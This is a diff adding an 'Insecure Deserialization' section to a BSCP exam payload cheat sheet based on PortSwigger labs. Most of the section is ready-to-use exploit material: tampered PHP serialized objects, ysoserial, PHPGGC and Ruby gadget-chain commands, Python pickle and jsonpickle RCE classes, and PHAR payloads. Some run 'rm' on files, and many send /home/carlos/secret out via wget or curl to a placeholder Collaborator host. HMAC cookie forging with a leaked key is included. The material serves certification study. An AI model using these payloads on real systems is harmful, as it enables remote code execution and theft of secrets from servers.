@@ -35,7 +35,7 @@ topics still to be filled in.
 | 13 | [Authentication](#authentication) | TODO |
 | 14 | [WebSockets](#websockets) | Filled |
 | 15 | [Web Cache Poisoning](#web-cache-poisoning) | Filled |
-| 16 | [Insecure Deserialization](#insecure-deserialization) | TODO |
+| 16 | [Insecure Deserialization](#insecure-deserialization) | Filled |
 | 17 | [Information Disclosure](#information-disclosure) | TODO |
 | 18 | [Business Logic Vulnerabilities](#business-logic-vulnerabilities) | TODO |
 | 19 | [HTTP Host Header](#http-host-header) | TODO |
@@ -3669,7 +3669,265 @@ XSS payloads for cached reflection contexts:
 
 ## Insecure Deserialization {#insecure-deserialization}
 
-> **TODO** - add Insecure Deserialization payloads.
+Payloads and workflow from the verified write-up ([Insecure Deserialization](/posts/insecuredeserialization/)), the three BSCP study sources (py-us3r, DingyShark, botesjuan), and PortSwigger Academy.
+
+> **Exam warning - do not reuse destructive lab payloads.** In the PortSwigger labs, the goal is usually to delete user `carlos` or `/home/carlos/morale.txt`. Those actions are intentionally destructive and dangerous in the exam. In the BSCP exam, use the same deserialization or gadget-chain entry point but replace the final action with reading `/home/carlos/secret` and exfiltrating it to Burp Collaborator or your exploit server. Do not run `rm /home/carlos/morale.txt`, do not call delete-user endpoints, and do not unlink files during the exam.
+
+### Lab Payloads - Destructive, Lab Use Only
+
+#### Lab Payload Type 1: Delete the User `carlos` (Admin Takeover)
+
+The first lab class is simple PHP property tampering. Change `admin` from `b:0` to `b:1`:
+
+```text
+O:4:"User":2:{s:8:"username";s:6:"wiener";s:5:"admin";b:1;}
+```
+
+If the application uses a loose comparison `==` against the admin token, try PHP type juggling by changing the token from a string to integer `0`:
+
+```text
+O:4:"User":2:{s:8:"username";s:13:"administrator";s:12:"access_token";i:0;}
+```
+
+The lab finishes by using the gained admin access to delete `carlos`:
+
+```http
+GET /admin/delete?username=carlos HTTP/2
+```
+
+**Do not use in the exam:** deleting an account is destructive and is not the exam objective. Use the same tampering technique to access admin functionality or read the target secret instead.
+
+#### Lab Payload Type 2: Delete `/home/carlos/morale.txt`
+
+The remaining lab payloads all finish by deleting `/home/carlos/morale.txt`. They are useful for learning the mechanics, but **do not send these destructive payloads in the exam**.
+
+**PHP - abuse application functionality (`avatar_link`):**
+
+```text
+O:4:"User":3:{s:8:"username";s:6:"wiener";s:12:"access_token";s:32:"gqsno6y0991srmdswuv90jqltje78vev";s:11:"avatar_link";s:23:"/home/carlos/morale.txt";}
+```
+
+Triggered with `POST /my-account/delete`. In the lab this deletes the avatar path and solves the lab; in the exam it would delete your own account and is not useful.
+
+**PHP - arbitrary object injection (`CustomTemplate`):**
+
+```text
+O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
+```
+
+`__destruct()` calls `file_exists($lock_file_path)` and then `unlink($lock_file_path)`. Exam-safe alternative: find a gadget or application feature that reads `/home/carlos/secret` or executes an exfiltration command instead of deleting a file.
+
+**Java - ysoserial:**
+
+```bash
+java -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64 -w 0
+```
+
+**PHP - PHPGGC Symfony:**
+
+```bash
+php phpggc Symfony/RCE4 exec 'rm /home/carlos/morale.txt' | base64 -w 0
+```
+
+**Ruby - documented Marshal gadget chain:**
+
+```bash
+ruby ruby_gen.rb 'rm /home/carlos/morale.txt'
+# Base64-encode the Marshal output and place it in the session cookie.
+```
+
+### Exam-Safe Payloads from the Three Study Sources
+
+The safe rule for all three sources: keep the serialized object or gadget chain, but change the final action to read and exfiltrate the secret.
+
+| Lab action | Exam-safe replacement |
+| :-- | :-- |
+| Delete user `carlos` | Use the auth bypass/admin access to read `/home/carlos/secret` or reach the admin-only secret page; never call `/admin/delete` |
+| `rm /home/carlos/morale.txt` | Execute `wget`/`curl` to send `/home/carlos/secret` to Burp Collaborator or your exploit server |
+| `unlink('/home/carlos/morale.txt')` | Do not use the file-deletion path in the exam; find a read/exfiltration gadget or class method |
+| `id` / `whoami` proof | Use a benign OAST callback (`wget`/`curl` to your Collaborator) and then exfiltrate the secret |
+
+#### 1. py-us3r - Lab Prioritisation and Workflow
+
+The [py-us3r BSCP Roadmap](https://py-us3r.github.io/bscp-roadmap-bscproadmap/#deserialization) lists the core exam-relevant PortSwigger deserialization labs:
+
+- `Arbitrary object injection in PHP`
+- `Exploiting Java deserialization with Apache Commons`
+- `Exploiting PHP deserialization with a pre-built gadget chain`
+
+Workflow from that roadmap:
+
+1. Do the labs twice - once while writing up the solution and again while taking exam notes.
+2. After the core labs, practise the mystery labs until the patterns are comfortable.
+3. In the exam, apply the same three patterns but do not reuse the lab's destructive objective.
+
+Exam-safe substitutions for the py-us3r lab list:
+
+- **PHP arbitrary object injection:** use the source disclosure and magic method to reach RCE/read, then exfiltrate `/home/carlos/secret`; do not use `unlink()` on `morale.txt`.
+- **Java Apache Commons:** generate an OAST exfiltration payload with ysoserial instead of `rm` (see botesjuan section below).
+- **PHP pre-built gadget chain:** use PHPGGC with an exfiltration command and sign the token if an HMAC is used.
+
+#### 2. DingyShark - Java Deserialization Scanner + ysoserial
+
+DingyShark's notes recommend installing **Java Deserialization Scanner** in Burp Suite and using **ysoserial** for Java payloads. They note that the Java JDK should be at least version 11.
+
+Lab example from DingyShark:
+
+```bash
+java -jar ysoserial-all.jar CommonsCollections2 "rm /home/carlos/morale.txt" | gzip -f | base64 -w 0
+```
+
+**Exam-safe Java payload (replace the destructive command):**
+
+```bash
+# Plain Base64 - most common for a session cookie
+java -jar ysoserial-all.jar CommonsCollections2 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' | base64 -w 0
+
+# Optional gzip variant only when the target expects gzip-compressed serialized data
+java -jar ysoserial-all.jar CommonsCollections2 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' | gzip -f | base64 -w 0
+```
+
+- Use `CommonsCollections2`/`4` for commons-collections4 targets, or `CommonsCollections1/3/5/6/7` for commons-collections 3.x targets.
+- On Java 16+, add the required `--add-opens` flags; JDK 11 avoids most of these issues.
+- Replace the session cookie with the generated Base64 string, URL-encode `+`, `/`, and `=` if needed, and check your Collaborator/OG for the exfiltrated secret.
+
+**Exam-safe Ruby payload from DingyShark's approach:** use the documented vakzz chain from [devcraft.io](https://devcraft.io/2021/01/07/universal-deserialisation-gadget-for-ruby-2-x-3-x.html) with an exfiltration command instead of `rm`:
+
+```bash
+ruby ruby_gen.rb 'wget http://OASTIFY.COM --post-file=/home/carlos/secret'
+```
+
+Run the generator with a Ruby version matching the target (Ruby 2.7 in the lab), then Base64-encode the Marshal output and put it in the `session` cookie. A `500` response with a Ruby traceback is expected; verify the Collaborator hit.
+
+#### 3. botesjuan - Practice-Exam `admin-prefs` and Symfony HMAC
+
+botesjuan's notes describe the BSCP practice-exam deserialization scenario:
+
+1. Intercept the admin panel request and find the serialized cookie named `admin-prefs`.
+2. Use the **Burp Deserialization Scanner** to identify the serialized Java object.
+3. Use ysoserial with a Collaborator exfiltration payload instead of a destructive command.
+4. Ignore a `500 Internal Server Error`; check the OASTIFY/Collaborator interaction log.
+
+**Practice-exam exam-safe Java payload:**
+
+```bash
+java -jar /opt/ysoserial/ysoserial.jar CommonsCollections3 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' | base64 -w 0
+```
+
+If `ysoserial` fails with an illegal-access error, switch to Java 11 or add the required `--add-opens` flags.
+
+**Symfony PHP pre-built gadget chain (safe version):**
+
+1. Request `/cgi-bin/phpinfo.php` and find the leaked `SECRET_KEY`.
+2. Send an invalid signed cookie to leak the framework version from the error (`Symfony Version: 4.3.6`).
+3. Generate a payload that exfiltrates the secret instead of deleting `morale.txt`:
+
+```bash
+php phpggc Symfony/RCE4 exec 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' | base64 -w 0
+```
+
+4. Sign the exact Base64 token with the leaked key:
+
+```php
+<?php
+$object = "OBJECT-GENERATED-BY-PHPGGC";
+$secretKey = "LEAKED-SECRET-KEY-FROM-PHPINFO.PHP";
+$cookie = urlencode('{"token":"' . $object . '","sig_hmac_sha1":"' . hash_hmac('sha1', $object, $secretKey) . '"}');
+echo $cookie;
+?>
+```
+
+5. Replace the `session` cookie and send the request.
+
+Notes:
+
+- Decide whether the PHPGGC output includes a trailing newline (`Cg==`). The newline is part of the token string if present and must be signed exactly as sent.
+- botesjuan's key exam tip: in the exam, read the source code to identify `unserialize()` and use PHPGGC to extract the secret out-of-band instead of deleting a file.
+- In the exam, verify the result in the Collaborator/exploit-server log; do not rely only on the HTTP response.
+
+### Additional Exam-Safe Cookbook
+
+#### PHP - signed cookie with safe exfiltration
+
+```bash
+php phpggc Symfony/RCE4 exec 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' | base64 -w 0
+```
+
+```php
+<?php
+$object = "BASE64-FROM-PHPGGC";
+$secretKey = "LEAKED-SECRET-KEY";
+$cookie = urlencode('{"token":"' . $object . '","sig_hmac_sha1":"' . hash_hmac('sha1', $object, $secretKey) . '"}');
+echo $cookie;
+?>
+```
+
+#### PHP - PHAR deserialization with safe exfiltration
+
+```bash
+phpggc -p phar Symfony/RCE4 exec 'wget http://OASTIFY.COM --post-file=/home/carlos/secret' -o exploit.phar
+```
+
+Upload the PHAR (it can be renamed to `.jpg`), then trigger the filesystem operation with:
+
+```text
+phar://uploads/<UPLOADED-FILE>
+```
+
+#### Python - Pickle safe exfiltration
+
+```python
+import pickle, base64, os
+
+class RCE:
+    def __reduce__(self):
+        return os.system, ("wget http://OASTIFY.COM --post-file=/home/carlos/secret",)
+
+print(base64.b64encode(pickle.dumps(RCE())).decode())
+```
+
+#### Python - JSONPickle safe exfiltration
+
+```python
+import jsonpickle, os
+
+class RCE:
+    def __reduce__(self):
+        return os.system, ("wget http://OASTIFY.COM --post-file=/home/carlos/secret",)
+
+print(jsonpickle.encode(RCE()))
+```
+
+#### Alternative exfiltration commands
+
+```bash
+wget http://OASTIFY.COM --post-file=/home/carlos/secret
+curl -X POST --data-binary @/home/carlos/secret http://OASTIFY.COM
+```
+
+### Exam Workflow
+
+1. Inspect cookies such as `session` and `admin-prefs`, plus hidden fields and serialized imports.
+2. URL-decode and Base64-decode; identify PHP (`O:`/`a:`), Java (`rO0AB`), Ruby (`BAh`), Python (`gAS`/pickle bytes), or PHAR (`phar://`).
+3. Test the simplest non-destructive manipulation first: change a role/admin flag or type-juggle a token. Do not call delete-user endpoints.
+4. Look for source disclosure (`file.php~`, `.bak`), magic methods, framework/version leaks, and signing keys (`phpinfo.php`).
+5. Choose the matching gadget chain/tool: ysoserial, PHPGGC, documented Ruby chain, Python `__reduce__`, or PHAR.
+6. Replace the lab's `rm`/delete action with the safe exfiltration command reading `/home/carlos/secret`.
+7. If the token is signed, compute the HMAC over the exact token bytes and send the signed cookie.
+8. Treat `500` as potentially successful; verify OOB Collaborator/exploit-server logs and exfiltrated secret.
+
+### Exam Checklist
+
+- [ ] Checked session/preferences cookies and decoded them?
+- [ ] Identified the serialization format and backend language?
+- [ ] Tried non-destructive property tampering first?
+- [ ] Avoided deleting `carlos` or `/home/carlos/morale.txt`?
+- [ ] Located source disclosure, magic methods, framework version, or leaked `SECRET_KEY`?
+- [ ] Selected the correct gadget chain for the installed library/framework version?
+- [ ] Replaced the lab command with a read/exfiltration command for `/home/carlos/secret`?
+- [ ] Correctly Base64/URL-encoded (and gzip-encoded if required) the payload?
+- [ ] Signed the exact token bytes if HMAC-protected?
+- [ ] Checked Collaborator/exploit-server logs after a `500` response?
 
 ## Information Disclosure {#information-disclosure}
 
